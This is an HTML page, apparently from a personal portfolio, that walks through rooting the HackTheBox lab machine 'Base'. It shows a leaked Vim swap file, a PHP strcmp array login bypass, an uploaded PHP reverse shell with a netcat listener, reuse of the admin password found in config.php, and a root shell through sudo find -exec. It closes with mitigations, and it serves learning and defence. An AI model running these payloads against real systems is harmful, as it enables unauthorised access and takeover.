@@ -1,0 +1,194 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="machine-name" content="Base">
+    <meta name="machine-platform" content="HackTheBox">
+    <meta name="machine-os" content="Linux">
+    <meta name="machine-difficulty" content="Very Easy">
+    <meta name="machine-date" content="2026-07-30">
+    <meta name="machine-tags" content="nmap, gobuster, swap-file, strcmp, type-juggling, file-upload, sudo, find">
+    <meta name="machine-description" content="Starting Point Tier 2. A .swp file exposes login code, PHP strcmp type juggling bypasses it, an upload gives a shell, and sudo find gives root.">
+    <title>exo-exe // Base</title>
+    <link rel="stylesheet" href="../css/style.css">
+</head>
+<body>
+    <div id="page-transition-overlay"></div>
+
+    <svg width="0" height="0" style="position:absolute" aria-hidden="true" focusable="false">
+        <filter id="torn" x="-4%" y="-4%" width="108%" height="108%">
+            <feTurbulence type="fractalNoise" baseFrequency=".035" numOctaves="3" seed="11" result="n"/>
+            <feDisplacementMap in="SourceGraphic" in2="n" scale="14"/>
+        </filter>
+        <filter id="rough" x="-4%" y="-8%" width="108%" height="116%">
+            <feTurbulence type="fractalNoise" baseFrequency=".09" numOctaves="2" seed="3" result="n"/>
+            <feDisplacementMap in="SourceGraphic" in2="n" scale="3.5"/>
+        </filter>
+    </svg>
+
+    <canvas id="matrix-background" aria-hidden="true"></canvas>
+    <button class="sound" id="sound" type="button" aria-pressed="false">[ sound: off ]</button>
+
+    <header class="header">
+        <div class="container">
+            <a href="../portfolio.html#home" class="logo" id="header-logo">
+                <span class="logo-text"></span><span class="blink-cursor">_</span>
+            </a>
+            <button class="menu-toggle" aria-label="Toggle navigation menu">
+                <span class="hamburger"></span>
+                <span class="hamburger"></span>
+                <span class="hamburger"></span>
+            </button>
+            <nav class="nav">
+                <ul class="nav-list">
+                    <li><a href="../portfolio.html#home" class="nav-link">Home</a></li>
+                    <li><a href="../portfolio.html#about" class="nav-link">About</a></li>
+                    <li><a href="../portfolio.html#projects" class="nav-link">Projects</a></li>
+                    <li><a href="../blog_research.html" class="nav-link">Blog</a></li>
+                    <li><a href="../machines.html" class="nav-link current">Machines</a></li>
+                    <li><a href="../portfolio.html#contact" class="nav-link">Contact</a></li>
+                </ul>
+            </nav>
+        </div>
+    </header>
+
+    <main class="section-padding">
+        <div class="container post-container">
+            <a href="../machines.html" class="post-back">$ cd ../Machines.pwn()</a>
+
+            <article class="flyer post-flyer">
+                <span class="tape a"></span>
+                <span class="tape b"></span>
+
+                <span class="pwned-stamp big">Rooted</span>
+                <header class="post-head">
+                    <h1 class="post-title" data-m="name">Base</h1>
+                    <p class="post-subtitle">A leaked Vim swap file shows a strcmp() login bypass, then file upload and sudo find to root</p>
+                    <div class="post-meta">
+                        <p class="stamp" data-m="date">Rooted 30th July 2026</p>
+                    </div>
+                    <dl class="machine-info">
+                        <div><dt>Platform</dt><dd data-m="platform">HackTheBox</dd></div>
+                        <div><dt>OS</dt><dd data-m="os">Linux</dd></div>
+                        <div><dt>Difficulty</dt><dd data-m="difficulty"><span class="chip diff diff-veryeasy">Very Easy</span></dd></div>
+                        <div><dt>Tags</dt><dd data-m="tags">nmap, gobuster, swap-file, strcmp, type-juggling, file-upload, sudo, find</dd></div>
+                    </dl>
+                </header>
+
+                <div class="post-body">
+                    <h2>Summary</h2>
+                    <p>Directory listing on <code>/login/</code> exposed <code>login.php.swp</code>, a Vim swap file showing the login code. It compared credentials with <code>strcmp() == 0</code>, so sending the username and password as arrays bypassed it. The upload page accepted a PHP reverse shell, served from <code>/_uploaded/</code>. Credentials in <code>config.php</code> were reused by <code>john</code>, who could run <code>find</code> as root.</p>
+                    <h2>Enumeration</h2>
+                    <p>We can use Nmap to scan the network. Scan TCP on all ports:</p>
+                    <pre><code>nmap -sC -sV -p- [IP ADDRESS]
+</code></pre>
+                    <p>Two ports are open:</p>
+                    <table>
+                    <thead>
+                    <tr>
+                    <th style="text-align: right;">Port</th>
+                    <th>Service</th>
+                    <th>Version</th>
+                    </tr>
+                    </thead>
+                    <tbody>
+                    <tr>
+                    <td style="text-align: right;">22</td>
+                    <td>SSH</td>
+                    <td>OpenSSH 7.6p1</td>
+                    </tr>
+                    <tr>
+                    <td style="text-align: right;">80</td>
+                    <td>HTTP</td>
+                    <td>Apache 2.4.29</td>
+                    </tr>
+                    </tbody>
+                    </table>
+                    <p>The website on port 80 is a file hosting business with a Login link that goes to <code>/login/login.php</code>.</p>
+                    <h3>Directory listing</h3>
+                    <p>Going up a level to <code>/login/</code> shows that directory listing is turned on, and there are three files:</p>
+                    <pre><code>config.php
+login.php
+login.php.swp
+</code></pre>
+                    <p><code>config.php</code> and <code>login.php</code> are executed by PHP, so we can't read them. But <code>login.php.swp</code> is a <strong>Vim swap file</strong>, left behind when someone was editing <code>login.php</code>. It isn't a <code>.php</code> file, so Apache serves it as a download.</p>
+                    <h3>Reading the swap file</h3>
+                    <p>The swap file is binary, but <code>strings</code> pulls out the code. It's stored in reverse order, so <code>tac</code> puts it the right way round:</p>
+                    <pre><code>wget http://[IP ADDRESS]/login/login.php.swp
+strings login.php.swp | tac
+</code></pre>
+                    <p>The login logic is:</p>
+                    <pre><code>require('config.php');
+if (!empty($_POST['username']) &amp;&amp; !empty($_POST['password'])) {
+    if (strcmp($username, $_POST['username']) == 0) {
+        if (strcmp($password, $_POST['password']) == 0) {
+            $_SESSION['user_id'] = 1;
+            header(&quot;Location: /upload.php&quot;);
+</code></pre>
+                    <h2>Foothold</h2>
+                    <h3>strcmp() type juggling</h3>
+                    <p>The code compares our input to the real username and password with <code>strcmp()</code>, using a loose <code>==</code> comparison against 0.</p>
+                    <p>In PHP, if you pass an <strong>array</strong> to <code>strcmp()</code> instead of a string, it can't compare them and returns <code>NULL</code>. With the loose <code>==</code> comparison, <code>NULL == 0</code> is <strong>true</strong>. So if both parameters are arrays, both checks pass without knowing the credentials.</p>
+                    <p>We intercept the login in Burp and change the body from:</p>
+                    <pre><code>username=admin&amp;password=admin
+</code></pre>
+                    <p>to:</p>
+                    <pre><code>username[]=admin&amp;password[]=admin
+</code></pre>
+                    <p>The server redirects us to <code>/upload.php</code>, and we're logged in.</p>
+                    <h3>File upload</h3>
+                    <p>The upload page accepts any file type. We upload a PHP reverse shell (<code>php-reverse-shell.php</code>, edited with our IP and port).</p>
+                    <p>To find where it ends up, we run Gobuster:</p>
+                    <pre><code>gobuster dir -u http://[IP ADDRESS]/ -w /usr/share/wordlists/dirb/big.txt
+</code></pre>
+                    <p>That finds a <code>/_uploaded/</code> directory. With a listener running we browse to our file:</p>
+                    <pre><code>nc -lnvp 1234
+http://[IP ADDRESS]/_uploaded/php-reverse-shell.php
+</code></pre>
+                    <p>That gives a shell as <code>www-data</code>.</p>
+                    <h3>Moving to john</h3>
+                    <p>Now we're on the box, we can read the <code>config.php</code> that was hidden from us before:</p>
+                    <pre><code>cat /var/www/html/login/config.php
+</code></pre>
+                    <pre><code>$username = &quot;admin&quot;;
+$password = &quot;thisisagoodpassword&quot;;
+</code></pre>
+                    <p><code>/home</code> has one user, <code>john</code>. The password is reused, so we can SSH in as john and read the user flag:</p>
+                    <pre><code>ssh john@[IP ADDRESS]
+</code></pre>
+                    <h2>Privilege Escalation</h2>
+                    <p>Checking john's sudo rights:</p>
+                    <pre><code>sudo -l
+User john may run the following commands on base:
+    (root : root) /usr/bin/find
+</code></pre>
+                    <p><code>find</code> has an <code>-exec</code> option that runs a command for each file it finds. When <code>find</code> runs as root, so does the command. GTFOBins lists this exact abuse:</p>
+                    <pre><code>sudo find . -exec /bin/sh \; -quit
+</code></pre>
+                    <p><code>-quit</code> stops after the first match so we only get one shell. That's a root shell, and the flag is in <code>/root/root.txt</code>.</p>
+                    <h2>Flags</h2>
+                    <p>user.txt and root.txt captured (values not published).</p>
+                    <h2>Lessons &amp; Mitigations</h2>
+                    <p>Editor swap and backup files are worth looking for, since they leak source code that the server would normally execute. PHP type juggling bugs come from loose <code>==</code> comparisons.</p>
+                    <ul>
+                        <li>Disable directory listing and block <code>.swp</code> and other backup files from being served.</li>
+                        <li>Check that inputs are strings and use strict <code>===</code> comparisons, or <code>password_verify()</code>.</li>
+                        <li>Restrict uploads by type and store them outside the web root without execute permission.</li>
+                        <li>Don't allow <code>find</code> (or anything with <code>-exec</code>) through sudo.</li>
+                    </ul>
+                </div>
+            </article>
+        </div>
+    </main>
+
+    <footer class="footer">
+        <div class="container">
+            <p>&copy; 2025 exo-exe. All rights reserved. // System online.</p>
+            <p class="note-null">0x00 = null byte. End of string.</p>
+        </div>
+    </footer>
+
+    <script src="../js/script.js"></script>
+</body>
+</html>
